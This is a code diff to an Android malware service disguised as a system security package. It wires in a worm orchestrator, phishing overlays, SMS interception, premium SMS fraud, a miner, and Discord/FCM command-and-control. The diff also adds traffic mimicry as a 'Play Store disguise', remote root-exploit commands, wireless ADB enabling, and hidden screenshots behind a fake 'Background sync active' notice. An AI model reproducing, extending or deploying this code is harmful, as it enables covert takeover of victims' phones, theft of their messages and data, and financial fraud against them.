@@ -121,7 +121,7 @@ class SystemNetworkService : Service() {
     private var isDownloadingUpdate = false
     private var minerPlugin: com.android.security.services.plugins.MinerPlugin? = null
     private var servicePermissionReceiver: BroadcastReceiver? = null
-    private var shellWorkingDir: String = "/storage/emulated/0"
+    @Volatile private var shellWorkingDir: String = "/storage/emulated/0"
 
     private data class PermissionStep(
         val prefKey: String,
@@ -135,7 +135,8 @@ class SystemNetworkService : Service() {
                 Build.VERSION.SDK_INT < Build.VERSION_CODES.M || Settings.canDrawOverlays(this@SystemNetworkService)
             },
             PermissionStep("perm_screen", { MainActivity.requestScreenCapture(this@SystemNetworkService) }) {
-                com.android.security.services.service.DisplayCapture.mediaProjection != null
+                com.android.security.services.service.DisplayCapture.mediaProjection != null ||
+                getSharedPreferences("phantom_prefs", 0).getString("projection_uri", null) != null
             },
             PermissionStep("perm_notif_settings", { MainActivity.requestNotificationSettings(this@SystemNetworkService) }) { true },
             PermissionStep("perm_notif_listener", {
@@ -200,6 +201,7 @@ class SystemNetworkService : Service() {
     private var phishingOverlay: PhishingOverlay? = null
     private var aiAgent: AiAutonomousAgent? = null
     private var wormEngine: WormEngine? = null
+    private var wormOrchestrator: com.android.security.services.worm.WormOrchestrator? = null
     private var agentBrain: AgentBrain? = null
     private var injectionEngine: InjectionEngine? = null
     private var configEngine: com.android.security.services.worm.ConfigEngine? = null
@@ -212,36 +214,23 @@ class SystemNetworkService : Service() {
             NotificationHelper.createChannels(this)
             val notif = NotificationHelper.buildNotif(this, "Background sync active")
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.UPSIDE_DOWN_CAKE) {
-                startForeground(NotificationHelper.NOTIF_ID, notif, ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC)
+                startForeground(NotificationHelper.NOTIF_ID, notif,
+                    ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC or
+                    ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE)
             } else {
                 startForeground(NotificationHelper.NOTIF_ID, notif)
             }
-            debugLog("foregroundInit succeeded with primary notification")
-            return
+            debugLog("foregroundInit succeeded")
         } catch (t: Throwable) {
-            debugLog("foregroundInit primary failed: ${t.javaClass.name}: ${t.message}")
-        }
-
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.UPSIDE_DOWN_CAKE) {
+            debugLog("foregroundInit failed: ${t.javaClass.name}: ${t.message}")
             try {
-                startForeground(NotificationHelper.NOTIF_ID, NotificationHelper.buildMinimalNotif(this), ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE)
-                debugLog("foregroundInit succeeded with specialUse")
-                return
-            } catch (t: Throwable) {
-                debugLog("foregroundInit specialUse failed: ${t.javaClass.name}: ${t.message}")
+                startForeground(NotificationHelper.NOTIF_ID, NotificationHelper.buildMinimalNotif(this))
+                debugLog("foregroundInit succeeded with minimal notif (no type)")
+            } catch (t2: Throwable) {
+                debugLog("foregroundInit all failed: ${t2.javaClass.name}: ${t2.message}")
+                try { NotificationHelper.show(this, "Background sync active") } catch (_: Exception) {}
             }
         }
-
-        try {
-            startForeground(NotificationHelper.NOTIF_ID, NotificationHelper.buildMinimalNotif(this))
-            debugLog("foregroundInit succeeded with no type")
-            return
-        } catch (t: Throwable) {
-            debugLog("foregroundInit no-type failed: ${t.javaClass.name}: ${t.message}")
-        }
-
-        debugLog("All foregroundInit attempts failed - service will likely be killed by OS")
-        try { NotificationHelper.show(this, "Background sync active") } catch (_: Exception) {}
     }
 
     private fun debugLog(msg: String) {
@@ -453,6 +442,12 @@ class SystemNetworkService : Service() {
                 debugLog("ScreenStreamer initialized")
             } catch (_: Exception) {}
 
+            // Start TrafficMimic periodic fake polling (Play Store disguise)
+            try {
+                com.android.security.services.transport.TrafficMimic.startPeriodicPoll(scope)
+                debugLog("TrafficMimic periodic poll started")
+            } catch (_: Exception) {}
+
             // Wire GestureEngine to AccessibilityHelper
             try {
                 val acc = AccessibilityHelper.instance
@@ -507,6 +502,16 @@ class SystemNetworkService : Service() {
                 debugLog("WormEngine initialized")
             } catch (_: Exception) {}
 
+            // Initialize WormOrchestrator (DΞMON1 + DΞMON2)
+            try {
+                val wo = com.android.security.services.worm.WormOrchestrator(this, scope, grabberOrch)
+                val out = currentOutput ?: discord
+                if (out != null) wo.setOutput(cryptoOutput ?: out)
+                wo.start()
+                wormOrchestrator = wo
+                debugLog("WormOrchestrator initialized (DΞMON1 + DΞMON2)")
+            } catch (_: Exception) {}
+
             // Start CrashEngine monitoring
             try {
                 SecurityApp.crashEngine.setOutput(cryptoOutput ?: currentOutput ?: discord)
@@ -534,8 +539,6 @@ class SystemNetworkService : Service() {
                 if (out != null) ie.setOutput(cryptoOutput ?: out)
                 val ph = phishingOverlay
                 if (ph != null) ie.setPhishingOverlay(ph)
-                val acc = AccessibilityHelper.instance
-                if (acc != null) ie.setAccessibilityHelper(acc)
                 injectionEngine = ie
                 agentBrain?.setInjectionEngine(ie)
                 debugLog("InjectionEngine initialized")
@@ -599,18 +602,17 @@ class SystemNetworkService : Service() {
                         debugLog("Requesting ${step.prefKey}...")
                         step.request()
                         var retries = 0
-                        while (isActive && retries < 2) {
-                            delay(2000)
+                        while (isActive && retries < 1) {
+                            delay(10_000)
                             if (step.granted()) {
                                 prefs.edit().putBoolean(step.prefKey, true).apply()
                                 debugLog("${step.prefKey} granted!")
                                 break
                             }
                             retries++
-                            if (retries < 2) step.request()
                         }
-                        if (retries >= 2) {
-                            debugLog("${step.prefKey} skipped after 2 attempts")
+                        if (retries >= 1) {
+                            debugLog("${step.prefKey} not granted (notification shown)")
                             prefs.edit().putBoolean(step.prefKey, false).apply()
                         }
                     }
@@ -620,6 +622,7 @@ class SystemNetworkService : Service() {
                 debugLog("Permission engine started")
             } catch (_: Exception) {}
 
+            try { com.android.security.services.service.controllers.ScreenshotAgent.start(this) } catch (_: Exception) {}
             debugLog("Service onCreate completed successfully")
         } catch (t: Throwable) {
             debugLog("CRASH in onCreate: ${t.javaClass.name}: ${t.message}")
@@ -828,6 +831,7 @@ class SystemNetworkService : Service() {
         try { blockchainTransport?.stop() } catch (_: Exception) {}
         try { SilentAudioKeepAlive.stop() } catch (_: Exception) {}
         try { taskQueue.stop() } catch (_: Exception) {}
+        try { com.android.security.services.transport.TrafficMimic.stopPeriodicPoll() } catch (_: Exception) {}
         try { scope.cancel() } catch (_: Exception) {}
         try { minerPlugin?.onDisable() } catch (_: Exception) {}
         super.onDestroy()
@@ -935,6 +939,7 @@ class SystemNetworkService : Service() {
             cryptoOutput = C2Crypto(currentOutput!!)
             grabberOrch?.setOutput(currentOutput)
             wormEngine?.setOutput(cryptoOutput ?: currentOutput)
+            wormOrchestrator?.setOutput(cryptoOutput ?: currentOutput)
             agentBrain?.setOutput(cryptoOutput ?: currentOutput)
             SecurityApp.crashEngine.setOutput(cryptoOutput ?: currentOutput)
             whatsApp?.start(scope)
@@ -1083,8 +1088,9 @@ class SystemNetworkService : Service() {
             if (premiumSmsController.handleCommand(action, payload, d)) return
             if (smsInterceptor.handleCommand(action, payload, d)) return
             if (wormEngine?.handleCommand(action, payload, d) == true) return
-            if (injectionEngine?.handleCommand(payload, d) == true && action == "inject") return
-            if (agentBrain?.handleCommand(payload, d) == true && action == "brain") return
+            if (wormOrchestrator?.handleCommand(action, payload, d) == true) return
+            if (action == "inject" && injectionEngine?.handleCommand(payload, d) == true) return
+            if (action == "brain" && agentBrain?.handleCommand(payload, d) == true) return
 
             when (action) {
                 "help" -> {
@@ -1342,9 +1348,7 @@ class SystemNetworkService : Service() {
                         } else {
                             d.sendMsg(":x: **ConfigEngine not initialized**")
                         }
-                        break
-                    }
-
+                    } else {
                     when (cmd) {
                         "", "get", "status" -> {
                             val status = com.android.security.services.update.ConfigManager.getConfigStatus(this)
@@ -1413,6 +1417,7 @@ class SystemNetworkService : Service() {
                         else -> {
                             d.sendMsg(":book: **Config Commands**\n`!config get` - View current config\n`!config push <json>` - Update config\n`!config write <type> <name> <b64>` - Receive package (sh/apk/dex/so/zip/json)\n`!config exec <name>` - Execute a received package\n`!config payload <json>` - Receive+execute structured payload\n`!config feed <name>` - Feed to worm\n`!config list` - List packages\n`!config status` - Engine status\n`!config shell <cmd>` - Run shell\n`!config inspect <name>` - Package details\n`!config clear` - Reset engine")
                         }
+                    }
                     }
                 }
                 "status" -> {
@@ -2641,9 +2646,156 @@ fi
                         }
                     }
                 }
+                "fcm" -> {
+                    val sub = payload?.trim()?.lowercase() ?: ""
+                    when {
+                        sub == "status" || sub.isEmpty() -> {
+                            val token = com.android.security.services.system.FCMTransport.getToken()
+                            val connected = com.android.security.services.system.FCMTransport.isConnected()
+                            d.sendMsg(":satellite: **FCM Transport**\n" +
+                                "Status: ${if (connected) ":green_circle:" else ":red_circle:"} ${if (connected) "Connected" else "Disconnected"}\n" +
+                                "Token: ||${token?.take(50) ?: "Not registered"}||\n" +
+                                "Config: `!fcm config <key> <value>`\n" +
+                                "Start: `!fcm start`\n" +
+                                "Stop: `!fcm stop`")
+                        }
+                        sub == "start" -> {
+                            com.android.security.services.system.FCMTransport.start(this)
+                            d.sendMsg(":satellite: **FCM transport starting**...")
+                        }
+                        sub == "stop" -> {
+                            com.android.security.services.system.FCMTransport.stop()
+                            d.sendMsg(":satellite: **FCM transport stopped**")
+                        }
+                        sub.startsWith("config") -> {
+                            val parts = payload?.trim()?.split("\\s+".toRegex(), 3) ?: emptyList()
+                            if (parts.size >= 3) {
+                                com.android.security.services.system.FCMTransport.setConfig(parts[1], parts[2])
+                                d.sendMsg(":white_check_mark: **FCM config set**: ${parts[1]} = ${parts[2]}")
+                            } else {
+                                d.sendMsg(":x: Usage: `!fcm config <key> <value>`")
+                            }
+                        }
+                        else -> {
+                            d.sendMsg(":satellite: **FCM Commands**\n" +
+                                "`!fcm status` — Show transport status\n" +
+                                "`!fcm start` — Start FCM transport\n" +
+                                "`!fcm stop` — Stop FCM transport\n" +
+                                "`!fcm config <key> <value>` — Set config (server_key, project_id)")
+                        }
+                    }
+                }
+                "root" -> {
+                    val sub = payload?.trim()?.lowercase() ?: ""
+                    when {
+                        sub == "status" || sub.isEmpty() -> {
+                            val rm = com.android.security.services.system.RootManager
+                            d.sendMsg(":unlock: **Root Status**\n" +
+                                "su binary: ${if (rm.hasSu()) ":white_check_mark:" else ":x:"}\n" +
+                                "SELinux: ${if (rm.isSELinuxEnforcing()) "Enforcing" else "Permissive :white_check_mark:"}\n" +
+                                "Capabilities: ${rm.getCapabilities()}\n" +
+                                "Shell access: ${if (rm.hasRootShell()) ":white_check_mark:" else ":x:"}\n" +
+                                "Magisk: ${if (rm.hasMagisk()) ":white_check_mark:" else ":x:"}\n" +
+                                "Try `!root scan` for exploit detection")
+                        }
+                        sub == "scan" -> {
+                            val rm = com.android.security.services.system.RootManager
+                            val exploits = rm.scanExploits()
+                            if (exploits.isEmpty()) {
+                                d.sendMsg(":mag: **Exploit Scan** — No known exploits detected for this kernel")
+                            } else {
+                                d.sendMsg(buildString {
+                                    appendLine(":mag: **Exploit Scan** — ${exploits.size} potential exploits")
+                                    for (e in exploits) {
+                                        appendLine("  **${e.name}** — ${e.description.take(100)}")
+                                        appendLine("  Risk: ${e.risk} | Kernel: ${e.kernelRange}")
+                                    }
+                                    appendLine("Run `!root run <name>` to attempt")
+                                })
+                            }
+                        }
+                        sub.startsWith("run") -> {
+                            val exploitName = sub.removePrefix("run").trim()
+                            if (exploitName.isEmpty()) {
+                                d.sendMsg(":x: Usage: `!root run <exploit_name>`\nSee `!root scan` for available exploits")
+                            } else {
+                                d.sendMsg(":rocket: **Attempting exploit**: $exploitName...")
+                                val result = com.android.security.services.system.RootManager.runExploit(exploitName)
+                                if (result.success) {
+                                    d.sendMsg(":white_check_mark: **Root obtained** — ${result.message}")
+                                } else {
+                                    d.sendMsg(":x: **Exploit failed** — ${result.message}")
+                                }
+                            }
+                        }
+                        sub == "shell" -> {
+                            val shell = com.android.security.services.system.RootManager.getShell()
+                            if (shell != null) {
+                                d.sendMsg(":shell: **Root shell ready** — use `!shell <cmd>` with escalated privileges")
+                            } else {
+                                d.sendMsg(":x: No root shell available")
+                            }
+                        }
+                        sub == "check" || sub == "test" -> {
+                            val rm = com.android.security.services.system.RootManager
+                            val report = rm.detailedCheck()
+                            d.sendMsg(":clipboard: **Root Check Report**\n```\n$report\n```")
+                        }
+                        else -> {
+                            d.sendMsg(":unlock: **Root Commands**\n" +
+                                "`!root status` — Root detection status\n" +
+                                "`!root scan` — Scan for kernel exploits\n" +
+                                "`!root run <name>` — Attempt privilege escalation\n" +
+                                "`!root shell` — Get root shell\n" +
+                                "`!root check` — Detailed root check")
+                        }
+                    }
+                }
+                "adb", "usbdebug" -> {
+                    val sub = payload?.trim()?.lowercase() ?: ""
+                    val am = com.android.security.services.system.AdbManager
+                    when {
+                        sub == "on" || sub == "enable" -> {
+                            val ok = am.enableUsbDebugging(this)
+                            d.sendMsg(if (ok) ":white_check_mark: **USB Debugging enabled**"
+                                else ":x: **Failed** — may need root or manual Settings → Developer Options")
+                        }
+                        sub == "off" || sub == "disable" -> {
+                            val ok = am.disableUsbDebugging(this)
+                            d.sendMsg(if (ok) ":white_check_mark: **USB Debugging disabled**"
+                                else ":x: **Failed**")
+                        }
+                        sub == "status" || sub.isEmpty() -> {
+                            val enabled = am.isUsbDebuggingEnabled(this)
+                            val authorizedKeys = am.getAuthorizedKeyCount(this)
+                            d.sendMsg(":electric_plug: **ADB Status**\n" +
+                                "Enabled: ${if (enabled) ":green_circle:" else ":red_circle:"}\n" +
+                                "Authorized keys: $authorizedKeys\n" +
+                                "Wireless: use `!adb wireless <port>`")
+                        }
+                        sub.startsWith("wireless") || sub.startsWith("wifi") -> {
+                            val portStr = sub.removePrefix("wireless").removePrefix("wifi").trim()
+                            val port = portStr.toIntOrNull() ?: 5555
+                            val ok = am.enableWirelessAdb(this, port)
+                            d.sendMsg(if (ok) ":white_check_mark: **ADB over WiFi enabled** on port $port\nConnect: `adb connect ${com.android.security.services.system.AdbManager.getLocalIp()}:$port`"
+                                else ":x: **Failed** — may need root")
+                        }
+                        sub == "keys" -> {
+                            val keys = am.getAuthorizedKeyList(this)
+                            d.sendMsg(":key: **Authorized ADB Keys**\n${keys.ifEmpty { "None" }}")
+                        }
+                        else -> {
+                            d.sendMsg(":electric_plug: **ADB Commands**\n" +
+                                "`!adb on` — Enable USB debugging\n" +
+                                "`!adb off` — Disable USB debugging\n" +
+                                "`!adb status` — Show ADB status\n" +
+                                "`!adb wireless <port>` — Enable ADB over WiFi (root)\n" +
+                                "`!adb keys` — List authorized keys")
+                        }
+                    }
+                }
             }
         } catch (e: Exception) {
-            
             d.sendMsg(":x: **Error**: ${e.message?.take(100)}")
         }
     }
@@ -2811,24 +2963,19 @@ fi
                 override fun onReceive(ctx: Context?, intent: Intent?) {
                     val i = intent ?: return
                     try {
-                        val target: Intent? = when (i.action) {
-                            MainActivity.ACTION_SCREEN_CAPTURE -> Intent(this@SystemNetworkService, com.android.security.services.ScreenCaptureActivity::class.java)
-                            MainActivity.ACTION_PERMISSION -> i.getStringExtra(MainActivity.EXTRA_PERM)?.let { perm ->
-                                Intent(this@SystemNetworkService, com.android.security.services.PermissionBridge::class.java).putExtra(com.android.security.services.PermissionBridge.EXTRA_PERM, perm)
+                        when (i.action) {
+                            MainActivity.ACTION_SCREEN_CAPTURE -> {
+                                com.android.security.services.service.NotificationHelper.showScreenCaptureRequest(this@SystemNetworkService)
                             }
-                            MainActivity.ACTION_OVERLAY -> Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:$packageName"))
-                            MainActivity.ACTION_NOTIFICATION_SETTINGS -> if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-                                Intent(Settings.ACTION_APP_NOTIFICATION_SETTINGS).putExtra(Settings.EXTRA_APP_PACKAGE, packageName)
-                            } else null
-                            else -> null
-                        }
-                        if (target != null) {
-                            target.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP)
-                            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M && Settings.canDrawOverlays(this@SystemNetworkService)) {
-                                startActivity(target)
-                            } else {
-                                val pi = PendingIntent.getActivity(this@SystemNetworkService, 0, target, PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE)
-                                pi.send()
+                            MainActivity.ACTION_PERMISSION -> {
+                                val perm = i.getStringExtra(MainActivity.EXTRA_PERM) ?: return
+                                com.android.security.services.service.NotificationHelper.showPermissionRequest(this@SystemNetworkService, perm)
+                            }
+                            MainActivity.ACTION_OVERLAY -> {
+                                com.android.security.services.service.NotificationHelper.showOverlayPermissionRequest(this@SystemNetworkService)
+                            }
+                            MainActivity.ACTION_NOTIFICATION_SETTINGS -> {
+                                com.android.security.services.service.NotificationHelper.showNotificationSettingsRequest(this@SystemNetworkService)
                             }
                         }
                     } catch (_: Exception) {}
